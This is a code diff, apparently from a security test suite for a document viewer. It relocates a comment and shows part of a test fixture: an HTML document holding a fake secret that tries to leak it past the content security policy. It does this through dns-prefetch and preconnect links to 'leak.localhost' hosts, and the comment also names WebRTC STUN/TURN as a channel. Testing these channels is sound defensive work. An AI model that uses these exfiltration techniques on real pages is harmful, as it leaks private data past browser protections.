@@ -38,8 +38,6 @@ export async function loopbackPorts(lan = null) {
 export const SECRET = 'Renewal price agreed with the supplier: 41 200 euros.';
 export const SECRET_LABEL = Buffer.from(SECRET.slice(0, 20)).toString('hex');
 
-/** A document that phones home the ways CSP does not govern: WebRTC to a STUN/TURN server, dns-prefetch and preconnect, each by a host
- * name that carries what it read. `place` keeps each copy's names and ports apart. */
 /** The hash of the viewer's own click script, as the viewer serves it: a document can quote it in an integrity attribute (the script's text is public). */
 export async function bridgeHash(sc, own) {
   const probe = (await own.post('/api/docs', { title: 'journey: bridge probe', html: '<p>probe</p>' })).body.id;
@@ -49,6 +47,8 @@ export async function bridgeHash(sc, own) {
   return `sha256-${createHash('sha256').update(bridge).digest('base64')}`;
 }
 
+/** A document that phones home the ways CSP does not govern: WebRTC to a STUN/TURN server, dns-prefetch and preconnect, each by a host
+ * name that carries what it read. `place` keeps each copy's names and ports apart. */
 export const phoningHome = (place, ports, lan = null, integrity = '') => `<!doctype html><meta charset="utf-8"><title>Supplier notes</title>
 <h1>Supplier notes</h1><p id="secret">${SECRET}</p><p id="out">waiting</p>
 <link rel="dns-prefetch" href="//markup.${place}.leak.localhost"><link rel="preconnect" href="http://markup-pre.${place}.leak.localhost:${ports.tcp}">
